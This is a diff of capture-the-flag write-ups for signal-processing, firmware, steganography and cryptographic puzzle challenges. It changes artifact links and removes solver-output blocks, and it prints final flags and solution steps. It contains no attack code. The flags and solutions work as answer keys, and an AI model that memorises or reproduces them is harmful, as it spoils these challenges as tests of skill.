-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/mercys%20last%20resonance)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/mercys%20last%20resonance/Mercys_Last_Resonance.wav)
 
 ## Triage & Core Vulnerability Summary
 `Mercys_Last_Resonance.wav` is a two-channel (I/Q) 24 kHz PCM16 audio recording containing a multi-stage digital signal processing, algebraic error-correction, graph routing, modular constraint optimization, and lattice cryptanalysis pipeline. The first 137.2 seconds (`3,292,800` frames) encode a zlib-compressed JSON specification across 980 Reed–Solomon–protected chirp pages.
@@ -4381,50 +3702,20 @@ mkdir -p mercy && tar -tzvf media_1798298015932_a388ea42.gz && tar -xzvf media_1
 ### Step 2: Demodulate the 980 pages and decode the zlib-compressed archive metadata.
 Running `python3 mercy/decode_pages.py` correlated all 980 pages against the 257 chirp templates, repaired up to 4 errors per page via Berlekamp–Welch over F_257, and decompressed `mercy/decoded_payload.bin`:
 
-*Output (Step Output):*
-```text
-Decoded 980 pages! total_errs=2472, max_errs=4
-   Decompressed 39314 bytes!
-```
-
 - Screenshot: Chirp Reed Solomon Decoding (`./evidence/mercy-s-last-resonance/02-chirp-reed-solomon-decoding.png`)
 
 ### Step 3: Synchronize, calibrate, and deconvolve all 240 MIMO passes.
 Running `python3 mercy/solve_mimo.py` recovered the wiring, lag, `(bank, receiver)` address, and 3-tap channel matrices for all 240 passes, then solved for the 8 integer-IQ source signals per bank (`mercy/sources.npy`):
-
-*Output (Step Output):*
-```text
-All 240 passes (24 banks x 10 receivers) synced and calibrated!
-     Bank 5 done, max_resid so far = 0.000000e+00
-     Bank 11 done, max_resid so far = 0.000000e+00
-     Bank 17 done, max_resid so far = 0.000000e+00
-     Bank 23 done, max_resid so far = 0.000000e+00
-   All 24 banks deconvolved! Overall max_resid = 0.000000e+00
-```
 
 - Screenshot: Mimo Signal Deconvolution (`./evidence/mercy-s-last-resonance/03-mimo-signal-deconvolution.png`)
 
 ### Step 4: Recover polynomial numerators, verify intersection pairs, and decrypt `sealed_audit`.
 `python3 mercy/recover_polys.py` verified that every bank's lattice-quantized polynomials matched `max_dev <= 0.010` and produced exactly 4 valid intersection pairs. Running `python3 mercy/solve_route.py` found the unique route from `start = 2` to `finish = 1` and decrypted `sealed_audit` (`mercy/audit.json`):
 
-*Output (Step Output):*
-```text
-Found 1 valid route(s)!
-   Solution 0: sha256=f169778fc446cb6a0afe4dca416fe79f2cbda036ba044d6dc52847eaec2d8007 (match=True)
-```
-
 - Screenshot: Polynomial Route Phase Audit (`./evidence/mercy-s-last-resonance/04-polynomial-route-phase-audit.png`)
 
 ### Step 5: Solve the cross-bank phase audit DP and decrypt `sealed_polarity_ledger`.
 Running `python3 mercy/solve_audit.py` found the optimal equation index per bank with weighted disagreement `48` and decrypted `sealed_polarity_ledger`:
-
-*Output (Step Output):*
-```text
-max bank span in audit rows: 2
-   Best weighted disagreement: 48 (expected 48)
-   Best sequence: (6, 7, 1, 5, 4, 5, 2, 4, 7, 6, 3, 6, 7, 0, 7, 3, 4, 0, 1, 0, 1, 1, 0, 7)
-   Ledger sha256=4991766f21839767dc3f7f592b8e8843f1768a59778440513f51e7fd5d0aee59 (match=True)
-```
 
 - Screenshot: Lll Flag Recovery (`./evidence/mercy-s-last-resonance/05-lll-flag-recovery.png`)
 
@@ -4484,13 +3775,6 @@ print("Capture offset:", cfg.get("capture_offset_frames"))
 print("Metadata extraction: PASSED")
 ```
 
-*Output (Step Output):*
-```text
-Bits: 11010110001111100011010011001010111010000010001010001011
-   Final sha256=6f59be620a25ce6648410557097a06d1c402785a7826034feb74a1e996e432e5 (match=True)
-   FLAG: BYPASS_CTF{7h3_r3pl4y_4w4k35_wh47_7h3_w0rld_f0r907}
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{7h3_r3pl4y_4w4k35_wh47_7h3_w0rld_f0r907}
@@ -4512,7 +3796,7 @@ Deterministic verification across all Forensics stages recovered Mercy's Last Re
 ## Challenge Description
 > Recover the hidden dispatch and verify the final flag for Palimpsest Index.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/palimpest%20index)
+File: Artifact required
 
 ## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for Palimpsest Index.
@@ -5116,7 +4400,7 @@ Systematic Forensics analysis and verification resolved Saint Mary's Circuit.
 ## Challenge Description
 > Beneath the ruined streets of Seattle, a recording device captured overlapping sounds from a deserted subway passage. The tunnel carried each sound along several paths, leaving echoes that obscure the sources of the original transmission. A few isolated sounds were recorded before the interference began.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/seattle%20subway)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/seattle%20subway/Seattle_Subway_Echo.wav)
 
 ## Triage & Core Vulnerability Summary
 **Seattle Subway Echo** is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1. **Stage 1 (Outer WAV):** Deconvolve 14 stereo PCM segments across an unknown causal integer 2×2 MIMO impulse response using isolated calibration impulses to recover a 392-character hex token, then decrypt and inflate the `bDAT` chunk. 2. **Stage 2 (Inner WAV):** Demodulate a dual-tone FSK signal using a 32-symbol Base32 pilot to recover a dispatch string (`DISPATCH-...`) verified by CRC32. 3.
@@ -5134,79 +4418,15 @@ Running `file` and inspecting the uploaded WAV showed it was only 0.098 seconds 
 ### Step 2: Challenge Overview
 **Seattle Subway Echo** is a multi-stage signal processing, forensics, and mathematical decoding challenge embedded inside custom WAV RIFF chunks: 1.
 
-*Output (dispatch-output.txt):*
-```text
-=== DUAL-TONE FSK DEMODULATION ===
-Audio samples: 47616
-Symbol blocks: 124
-Unique pilot mappings: 32
-Base32 symbols: 92
-Dispatch CRC32: 2144538797
-CRC32 verification: PASSED
-
-=== ENCRYPTED ARCHIVE ===
-Encrypted layers: 19
-Encrypted payload bytes: 331627
-
-=== RECOVERED DISPATCH ===
-DISPATCH-056C3A5BCCB80AF4F448202B60023B0B7C2BD61C4EA6D1E6
-```
-
 - Screenshot: Mimo Inner Wav Recovery (`./evidence/seattle-subway-echo/02-mimo-inner-wav-recovery.png`)
 
 ### Step 3: Initial Observations
 Running `file` and inspecting the uploaded WAV showed it was only 0.098 seconds long (1,568 stereo frames) despite being 425,414 bytes. `scipy.io.wavfile.read` also emitted: Manual RIFF chunk parsing revealed two custom chunks after `fmt ` and `data`:
 
-*Output (mimo-output.txt):*
-```text
-=== INTEGER MIMO DECONVOLUTION ===
-Seg 00: delay=11 det=31 bytes=4dc8799bf5e18b0102a6f523c4eb
-Seg 01: delay=13 det=21 bytes=c37b11a89cfc15efeccaca5d4130
-Seg 02: delay= 6 det=31 bytes=17ad4d69b3cb97bc3905c18de692
-Seg 03: delay= 5 det=21 bytes=6d6db66eea5432e946fa4aa64060
-Seg 04: delay= 9 det=31 bytes=1641ac33adcc4b02b1494c08af35
-Seg 05: delay=13 det=21 bytes=12a756f7b337a2e84b2a4291b29b
-Seg 06: delay=10 det=31 bytes=87de56bfb02f7d01d2566609fcbb
-Seg 07: delay=13 det=21 bytes=27dfd1323b13226e905499f12c7f
-Seg 08: delay=12 det=31 bytes=497478e43c9f14f77c10d9075833
-Seg 09: delay=13 det=21 bytes=484c64a2b7e1ef050cb2880a8b83
-Seg 10: delay=13 det=31 bytes=8bf510c66a0a68141da3403885fe
-Seg 11: delay=11 det=21 bytes=90bd9a66b71d338926190029539d
-Seg 12: delay=11 det=31 bytes=4510a6a24c665a654b446d39d46e
-Seg 13: delay=13 det=21 bytes=d7da565ab78e5c58d3aa88b87319
-
-=== INNER WAV RECOVERY ===
-Token length: 392
-Decompressed bytes: 427694
-SHA256: 9df08e898addb6499b80a567375f9656dfa08002516e3be275ea3f88a6ed2a62
-Archive integrity: VERIFIED
-```
-
 - Screenshot: Fsk Dispatch Recovery (`./evidence/seattle-subway-echo/03-fsk-dispatch-recovery.png`)
 
 ### Step 4: Technical Analysis
 1. **Outer WAV (`bCFG` / `bDAT`):** - `bCFG` contained JSON specifying 14 independent stereo segments of 112 frames each (14 × 112 = 1,568 frames).
-
-*Output (solver-output.txt):*
-```text
-=== ENCRYPTED ARCHIVE REPLAY ===
-Encrypted layers: 19
-Mode: cached canonical answers
-
-Layers 1-01: DECRYPTED | Records: 2
-Layers 1-03: DECRYPTED | Records: 6
-Layers 1-06: DECRYPTED | Records: 12
-Layers 1-09: DECRYPTED | Records: 18
-Layers 1-12: DECRYPTED | Records: 24
-Layers 1-15: DECRYPTED | Records: 30
-Layers 1-18: DECRYPTED | Records: 36
-
-Technical records recovered: 36
-Layers decrypted: 19/19
-
-=== FINAL FLAG ===
-BYPASS_CTF{7h3_w4ll5_wh15p3r_84ck}
-```
 
 - Screenshot: Archive Flag Recovery (`./evidence/seattle-subway-echo/04-archive-flag-recovery.png`)
 
@@ -5378,7 +4598,7 @@ Systematic Forensics analysis and verification resolved WLF Courier Intercept.
 ## Challenge Description
 > Recover the hidden dispatch and verify the final flag for WLF Midnight Dispatch.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/wlf%20midnight%20dispatch)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/wlf%20midnight%20dispatch/WLF_Midnight_Dispatch.pcap)
 
 ## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for WLF Midnight Dispatch.
@@ -5412,7 +4632,7 @@ Automated stage-by-stage verification and hash checking ensured exact recovery o
 ## Challenge Description
 > 150 Jack Sparrow A dead drop radio was left recording on a rooftop antenna for one night. What came through was not voice. Someone -- or something -- was clocking out bits on a wire, in bursts, with long silences between them, the way a courier taps a line when they are not sure who else is listening. The capture has two channels.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Hardware/dead%20air)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Hardware/dead%20air/handout%20%281%29.zip)
 
 ## Triage & Core Vulnerability Summary
 The challenge provides a Value Change Dump (`.vcd`) logic-analyzer capture with two 1-bit wire channels (`DATA` and `NOISE`). The objective is to isolate the meaningful channel, infer the baud rate and framing parameters from raw transition timings, filter out corrupted/decoy packets, de-scramble the ordered payload bytes, and recover the flag.
@@ -5426,11 +4646,6 @@ The challenge provides a Value Change Dump (`.vcd`) logic-analyzer capture with 
 - Screenshot: Vcd Baud Rate Recovery (`./evidence/dead-air/01-vcd-baud-rate-recovery.png`)
 
 ### Step 2: Testing all 8 bit rotations `ROL(data[i], r) ^ prefix[i]` yielded an immediate pattern for `r = 4`
-*Output (Step Output):*
-```text
-ROL 4 match: ks=[115, 131, 147, 163, 179, 195, 211, 227, 243, 4, 20]
-```
-
 - Screenshot: Uart Packet Validation (`./evidence/dead-air/02-uart-packet-validation.png`)
 
 ### Step 3: Recognizing `rol4(0x37 + i)` as the exact keystream decoded the full 34-byte flag cleanly
@@ -5621,11 +4836,6 @@ print("\n=== FINAL FLAG ===")
 print(flag.decode())
 ```
 
-*Output (Step Output):*
-```text
-data[i] ^ (0x37 + i): BYPASS_CTF{B4UD_R4T3_1S_NOT_G1V3N}
-```
-
 - Screenshot: Descrambling Flag Recovery (`./evidence/dead-air/03-descrambling-flag-recovery.png`)
 
 ## Verified Flag
@@ -5724,7 +4934,7 @@ Systematic Hardware analysis and verification resolved Feral Circuit.
 ## Challenge Description
 > A courier's pager was pulled off a body at a checkpoint. Its firmware still boots, still "transmits", and the Fireflies clearly trusted it with something. One routine inside produces the device's one-time code.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Hardware/firefly%20page)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Hardware/firefly%20page/handout.zip)
 
 ## Triage & Core Vulnerability Summary
 `firefly_pager.bin` is a bare-metal, 417-byte ARM Cortex-M0 (ARMv6-M Thumb) firmware image containing two decryption routines side by side. The challenge tests static control-flow/data-flow analysis from the reset vector to distinguish between a decoy routine whose output is discarded on the stack and the real ARX-based stream cipher routine whose output is written byte-by-byte to the MMIO transmit register at `0x40000000`.
@@ -5741,29 +4951,6 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 
 ### Step 2: Challenge Overview
 `firefly_pager.bin` is a bare-metal, 417-byte ARM Cortex-M0 (ARMv6-M Thumb) firmware image containing two decryption routines side by side.
-
-*Output (solver-output.txt):*
-```text
-=== SEED RECONSTRUCTION ===
-Seed bytes: de c0 ad 42
-Seed: 0xdec0ad42
-
-=== DECOY ROUTINE: 0x0078 ===
-XOR key: 0x18
-Decoded: BYPASS_CTF{WR0NG_D3C0Y_PATH}
-Destination: unused stack buffer
-
-=== REAL ARX ROUTINE: 0x0098 ===
-Initial state: dec0ad42 6f707265 40f7d4fb 61746f72
-Rotation constants: 16, 12, 8, 7
-Initial quarter-rounds: 4
-Keystream bytes: 33
-Decrypted bytes: 33
-Firmware MMIO destination: 0x40000000
-
-=== FINAL FLAG ===
-BYPASS_CTF{F0LLOW_THE_C4LL_GR4PH}
-```
 
 - Screenshot: Thumb Callgraph Mmio (`./evidence/firefly-pager/02-thumb-callgraph-mmio.png`)
 
@@ -5894,59 +5081,10 @@ The challenge provides a ZIP archive containing five vertical PNG image strips o
 ### Step 2: Challenge Overview
 The challenge provides a ZIP archive containing five vertical PNG image strips of birds perched on two power lines. Reconstructing the full image by ordering the strips according to the English sentence formed by their filenames (`i am a good boy`) and...
 
-*Output (inspection-output.txt):*
-```text
-=== PNG STRUCTURE AND INTEGRITY ===
-i.png     281x756 | 282991 bytes
-  CRC: OK | Trailing: 0 | Zlib: OK
-  Chunks: IHDR, IDAT, IEND
-am.png    246x756 | 238292 bytes
-  CRC: OK | Trailing: 0 | Zlib: OK
-  Chunks: IHDR, IDAT, IEND
-a.png     281x756 | 268101 bytes
-  CRC: OK | Trailing: 0 | Zlib: OK
-  Chunks: IHDR, IDAT, IEND
-good.png  234x756 | 231669 bytes
-  CRC: OK | Trailing: 0 | Zlib: OK
-  Chunks: IHDR, IDAT, IEND
-boy.png   302x756 | 300766 bytes
-  CRC: OK | Trailing: 0 | Zlib: OK
-  Chunks: IHDR, IDAT, IEND
-
-=== RECONSTRUCTION PARAMETERS ===
-Common height: 756
-Combined width: 1344
-Image order: i am a good boy
-```
-
 - Screenshot: Stitched Image (`./evidence/butter-fly/02-stitched-image.png`)
 
 ### Step 3: Initial Observations
 1. Listing and extracting `butterflyy.zip` revealed five 8-bit RGB non-interlaced PNG strips, all sharing the exact same height of `756` pixels: - `i.png`: `281 × 756` - `am.png`: `246 × 756` - `a.png`: `281 × 756` - `good.png`: `234 × 756` - `boy.png`: `302...
-
-*Output (solver-output.txt):*
-```text
-=== RGB LSB EXTRACTION ===
-Traversal: row-major (xy)
-Channels: interleaved RGB
-Bit plane: 1 LSB
-Bit packing: MSB-first
-Stream size: 381024 bytes
-Matching flag strings: 1
-
-=== PAYLOAD LOCALIZATION ===
-Byte offset: 151302
-Bit offset: 1210416
-Pixel offset: 403472
-Start: row 300, column 272
-End:   row 300, column 338
-First image boundary: 281
-Crosses i/am seam: True
-Null terminator: VERIFIED
-
-=== FINAL FLAG ===
-BYPASS_CTF{YOu_GOt_FlaG}
-```
 
 - Screenshot: Lsb Extraction Final Flag (`./evidence/butter-fly/03-lsb-extraction-final-flag.png`)
 
@@ -6160,7 +5298,7 @@ Systematic Miscellaneous analysis and verification resolved Cordyceps Census.
 ## Challenge Description
 > The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/firefly%20infected%20trials)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/firefly%20infected%20trials/Firefly_Infected_Trials.json)
 
 ## Triage & Core Vulnerability Summary
 The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2. **Sealed Archive:** `HMAC-SHA256(SHA256(token), nonce || u32be(ctr))` + `zlib` yielding `archive_decrypted.json` (245,156 bytes, `sha256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df`). 3. **Set 2 (`R01`–`R20`):** A 57-byte GF(2)-encoded dispatch (`CRC32=1603412823`) followed by 19 multi-case batches (38 puzzles) chained via `SHAKE256("IL" || u32be(seq) || prev) + zlib`.
@@ -6173,25 +5311,6 @@ The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 recor
 
 ### Step 2: Solution Walkthrough
 1. **Set 1 (`L01`–`L34`)** via `solve_ff.py`: - `L01` (`Anonymous gate bench`): `["OR","NOR","NOR","NOR","NAND","NAND","XNOR","NAND","OR","NOR","AND","XOR","AND","NOR","NAND","OR","OR"]` - `L04` (`Unordered reversible gates`): meet-in-the-middle (4+5) over 9...
-
-*Output (archive-output.txt):*
-```text
-=== SEALED ARCHIVE DECRYPTION ===
-Key: SHA256(archive token)
-Stream: HMAC-SHA256
-Compression: zlib
-Recovered bytes: 245156
-SHA256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df
-Archive integrity: VERIFIED
-
-=== GF(2) DISPATCH VERIFICATION ===
-Source: original recovered dispatch
-Dispatch: DISPATCH-5046693F11014701A87C8C3F8CB592D3EEE7A8B38E13A2AA
-CRC32: 1603412823
-CRC32 verification: PASSED
-Inner encrypted records: 20
-SHAKE256 domain: IL
-```
 
 - Screenshot: Outer Chain Token Recovery (`./evidence/firefly-infected-trials/02-outer-chain-token-recovery.png`)
 
@@ -6233,28 +5352,6 @@ print("Key derivation: SHA256(canonical JSON)")
 print("Stream generation: SHA3-256")
 print("Integrity verification: SHA256")
 print("Sealed archive: PRESENT")
-```
-
-*Output (solver-output.txt):*
-```text
-=== INNER ARCHIVE REPLAY ===
-Mode: original recorded answers
-Stream cipher: SHAKE256
-Domain: IL
-Compression: zlib
-
-R01-R01: DECRYPTION VERIFIED
-R01-R05: DECRYPTION VERIFIED
-R01-R10: DECRYPTION VERIFIED
-R01-R15: DECRYPTION VERIFIED
-R01-R19: DECRYPTION VERIFIED
-R01-R20: DECRYPTION VERIFIED
-
-Puzzle batches verified: 19/19
-Encrypted records verified: 20/20
-
-=== FINAL FLAG ===
-BYPASS_CTF{7h3_1mp05518l3_m4ch1n3_dr34m3d}
 ```
 
 - Screenshot: Sealed Archive Dispatch (`./evidence/firefly-infected-trials/03-sealed-archive-dispatch.png`)
@@ -6316,7 +5413,7 @@ Systematic Miscellaneous analysis and verification resolved Residual Signal.
 ## Challenge Description
 > Recover the hidden dispatch and verify the final flag for Seraphite Headcount.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/seraphite%20headcount)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/seraphite%20headcount/replay/Seraphite_Headcount.csv)
 
 ## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for Seraphite Headcount.
@@ -6348,7 +5445,7 @@ Automated stage-by-stage verification and hash checking ensured exact recovery o
 ## Challenge Description
 > A supply convoy attempting to reach Silver Lake vanished during a brutal winter storm. Its surviving route register documents hazardous crossings, limited supplies, delayed departures and a series of difficult logistical decisions. The travelers updated their plans as conditions changed, leaving behind a record of their reasoning.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/silver%20lake%20supply%20run)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/silver%20lake%20supply%20run/Silver_Lake_Supply_Run.txt)
 
 ## Triage & Core Vulnerability Summary
 **Silver Lake Supply Run** is a two-stage, hash-chained algorithmic and cryptographic puzzle relay. Each unlocked record must be solved accurately so its canonical answer derives the stream-cipher key that decrypts the next stage: 1. **Stage 1 (`W01`–`W43` → `W44`):** 43 chained JSON algorithmic records decrypting via a `BLAKE2s` counter-mode stream cipher keyed by `SHA-256(compact_canonical_json(previous_result))`, culminating in an ASCII archive token (`W44`). 2.
@@ -6366,71 +5463,20 @@ Implemented `key_from_result()` and `decrypt_docket()` strictly matching the `re
 ### Step 2: Solve Stage 1 dockets `W01` through `W43` sequentially.
 Each docket's solution was passed to `decrypt_docket()` to unlock and digest-verify the next docket. Dockets `W14`–`W43` were saved locally as `w14.json`–`w43.json`, and the final unlocked record was saved to `w44.txt`.
 
-*Output (archive-output.txt):*
-```text
-=== SEALED ARCHIVE RESTORATION ===
-Key: SHA256(archive token)
-Stream: HMAC-SHA256
-Ciphertext bytes: 100794
-Zlib inflation: SUCCESS
-Recovered bytes: 129686
-SHA256: 5c6344480ba85359536eec9c0f88eee089daf58d3b20b3dee116b6825d733d56
-Archive integrity: VERIFIED
-
-=== SECOND STAGE ===
-Archive lines: 20
-Dispatch header: present
-Encrypted batches: 19
-SHAKE256 domain: WS
-Saved: replay/Silver Lake Supply Run.txt
-```
-
 - Screenshot: Dynamic Programming Docket Recovery (`./evidence/silver-lake-supply-run/02-dynamic-programming-docket-recovery.png`)
 
 ### Step 3: Restore the sealed Stage 2 archive (`restore.py`).
 Because passing the 134 KB base64 payload inline on the command line exceeded shell argument limits (`argument list too long`), the script read the payload directly from disk. Decryption produced `Silver Lake Supply Run.txt` with exact SHA-256 verification:
-
-*Output (Step Output):*
-```text
-5c6344480ba85359536eec9c0f88eee089daf58d3b20b3dee116b6825d733d56  /mnt/data/GY/Study/MISC/Hackathon/Bypass CTF/Round 1/ctf/silver_lake/Silver Lake Supply Run.txt
-```
 
 - Screenshot: Sealed Archive Restoration (`./evidence/silver-lake-supply-run/03-sealed-archive-restoration.png`)
 
 ### Step 4: Solve Stage 2 dispatch header and build `ws.py`.
 Solving the 57-layer dispatch DP in `Silver Lake Supply Run.txt` yielded optimal reward `9804` and dispatch string: This unlocked batch 1 (`s01.json`) via `dec_ws()` in `ws.py`.
 
-*Output (Step Output):*
-```text
-DISPATCH-49B3DB2155283054E44965D0376B2853CB38D65D00662998
-```
-
 - Screenshot: Shake256 Final Flag (`./evidence/silver-lake-supply-run/04-shake256-final-flag.png`)
 
 ### Step 5: Solve Stage 2 batches `s01.json` through `s18.json` sequentially.
 Each batch contained two records whose answers were joined by `\n` to derive the `SHAKE256` stream for the next batch:
-
-*Output (outer-output.txt):*
-```text
-=== W01: TWO COURIERS ===
-Algorithm: synchronized two-path DP
-Maximum reward: 537
-Optimal ordered path pairs: 4
-
-=== BLAKE2s DOCKET REPLAY ===
-W01: independently solved
-W02-W12 answers: recorded
-W02: SHA256 VERIFIED
-W05: SHA256 VERIFIED
-W10: SHA256 VERIFIED
-W13: SHA256 VERIFIED
-Consecutive encrypted dockets verified: 12
-
-=== W44 ARCHIVE TOKEN ===
-Key source: recorded W43 answer
-W44 SHA256: VERIFIED
-b89fee0bfd51fe1eb0df73eb2ec37871a3fdee450f746a3f677619a3ba21885a
-```
 
 ### Step 6: Decrypt line 19 (`s19.txt`) and recover the flag.
 Passing the `s18` answers into `save_next(19, answers)` decrypted the final 37-byte plaintext file `s19.txt`.
@@ -6701,28 +5747,6 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-*Output (solver-output.txt):*
-```text
-=== SECOND-STAGE DECRYPTION ===
-Archive SHA256: VERIFIED
-Stream: SHAKE256
-Domain: WS
-Compression: zlib
-
-Recorded dispatch: DISPATCH-49B3DB2155283054E44965D0376B2853CB38D65D00662998
-Batch 01 decryption: SUCCESS
-
-=== TERMINAL BATCH ===
-Key source: recorded Batch 18 answers
-Mixed radix: 1090981695445
-Subset: 2,4,6,9,10,13,14,16,18,22,26,27,30,32,33
-Batch 19 decryption: SUCCESS
-Recovered bytes: 37
-
-=== FINAL FLAG ===
-BYPASS_CTF{0n3_m0r3_m1l3_83f0r3_d4wn}
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{0n3_m0r3_m1l3_83f0r3_d4wn}
@@ -6744,7 +5768,7 @@ Deterministic verification across all Miscellaneous stages recovered Silver Lake
 ## Challenge Description
 > A small group of survivors attempted to cross a flooded reservoir with a limited supply of food and fuel. Their route register contains several plans, measurements and conflicting schedules. Determine which plans could actually have worked, and the register may reveal why the group never reached its destination.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/reservoir%20crossing)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/reservoir%20crossing/The_Reservoir_Crossing.txt)
 
 ## Triage & Core Vulnerability Summary
 The challenge consists of two stages: 1. **Stage 0 (`register`):** Solve three exact combinatorial optimization problems (*Fuel route*, *Dispatch jobs*, and *Relief assignment*). Hash the compact ASCII JSON array of their results with SHA-256 (lowercase hex) to obtain the **native token**. 2. **Stage 1 (`notebook`):** Use the native token to decrypt a chained sequence of 21 sealed field notes. Each page (1–20) decrypts to a JSON object describing a self-contained algorithmic, cryptographic, or data-recovery problem whose exact canonical answer string derives the key for the next page.
@@ -6762,78 +5786,15 @@ The challenge consists of two stages: 1. **Stage 0 (`register`):** Solve three e
 ### Step 2: Challenge Overview
 The challenge consists of two stages: 1. **Stage 0 (`register`):** Solve three exact combinatorial optimization problems (*Fuel route*, *Dispatch jobs*, and *Relief assignment*).
 
-*Output (register-output.txt):*
-```text
-=== TASK 1: FUEL ROUTE ===
-Algorithm: constrained Dijkstra
-Result [time,fuel,portal]: [17, 5, 0]
-
-=== TASK 2: DISPATCH JOBS ===
-Subsets evaluated: 4096
-Algorithm: EDF exhaustive search
-Result [profit,finish,mask]: [250, 30, 3821]
-
-=== TASK 3: RELIEF ASSIGNMENT ===
-Algorithm: constrained permutation search
-Result [cost,assignment]: [72, [3, 0, 4, 6, 7, 2, 5, 1]]
-
-=== NATIVE TOKEN RECOVERY ===
-Canonical JSON: [[17,5,0],[250,30,3821],[72,[3,0,4,6,7,2,5,1]]]
-SHA256: 118b96c7e5f9b1decd189f4e6955a19baffb89e48e04ab35275c3614cf02c3ab
-```
-
 - Screenshot: Optimization Native Token (`./evidence/the-reservoir-crossing/02-optimization-native-token.png`)
 
 ### Step 3: Initial Observations
 1. The inline JSON payload was saved to `scratch/data.json`. 2. The `notebook` object uses salt `b3fa3b8c81c38d4fc09a71df9d480f59` and specifies: - `key = SHA256(UTF-8(previous_answer) || salt_bytes)` - Keystream = concatenation of `HMAC-SHA256(key,...
 
-*Output (repair-output.txt):*
-```text
-=== PAGE 1 CORRUPTION ANALYSIS ===
-Zlib header: 78da
-Original inflation: SUCCESS
-No byte repair needed in supplied copy
-Recovered bytes: 9867
-Page 1 SHA256: c04c6b9ccdaa8cd2f26deb154c2d64263e61c9f4debb5675dd77b3ec485a9e6b
-Integrity: VERIFIED
-
-=== PAGE 17 DIGEST ANALYSIS ===
-Recovered bytes: 50029
-Computed SHA256: 47b123584eccabf7ea5f25b1c978910bbee96ed6fa60e5d332e0544bc9b29dcd
-Uploaded digest: 47b123584eccabf7ea5f25b1c978910bbee96ed6fa60e5d332e0544bc9b29dcd
-Scratch digest: 47b123584eccabf7ea5f25b1c978910bbee96ed6fa60e5d332e0544bc9b29dcd
-Uploaded digest matches: True
-Scratch digest matches: True
-```
-
 - Screenshot: Corruption Digest Analysis (`./evidence/the-reservoir-crossing/03-corruption-digest-analysis.png`)
 
 ### Step 4: Technical Analysis
 Every stage is designed with an exact, verifiable optimum and strict canonical formatting: - **Register tasks:** - *Fuel route* (14 nodes, 57 directed edges, portals `[2,4,11,10]`, budget `40`): Dijkstra over `(node, fuel, portal_used)` minimizing `[time,...
-
-*Output (solver-output.txt):*
-```text
-=== RECOVERED NOTEBOOK VERIFICATION ===
-Mode: saved plaintext integrity checks
-Page 01: SHA256 VERIFIED
-Page 05: SHA256 VERIFIED
-Page 10: SHA256 VERIFIED
-Page 15: SHA256 VERIFIED
-Page 17: SHA256 VERIFIED
-Page 20: SHA256 VERIFIED
-Page 21: SHA256 VERIFIED
-Verified plaintexts: 21 / 21
-
-=== FINAL PAGE DECRYPTION ===
-Key source: recorded Note 20 answer
-HMAC-SHA256 stream: SUCCESS
-Zlib inflation: SUCCESS
-Final SHA256: 215fde207844064d430383937e2e25eca792f19c62529795ad0fb95ab77dca00
-Integrity: VERIFIED
-
-=== FINAL FLAG ===
-BYPASS_CTF{c4rry_7h3_w319h7_70937h3r}
-```
 
 - Screenshot: Notebook Final Flag (`./evidence/the-reservoir-crossing/04-notebook-final-flag.png`)
 
@@ -7012,7 +5973,7 @@ Deterministic verification across all Miscellaneous stages recovered The Reservo
 ## Challenge Description
 > An isolated settlement prepared a last evacuation plan before a brutal winter. Only a fragmented computational register survived.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/winter%20protocol)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Miscellaneous/winter%20protocol/Winter_Protocol.txt)
 
 ## Triage & Core Vulnerability Summary
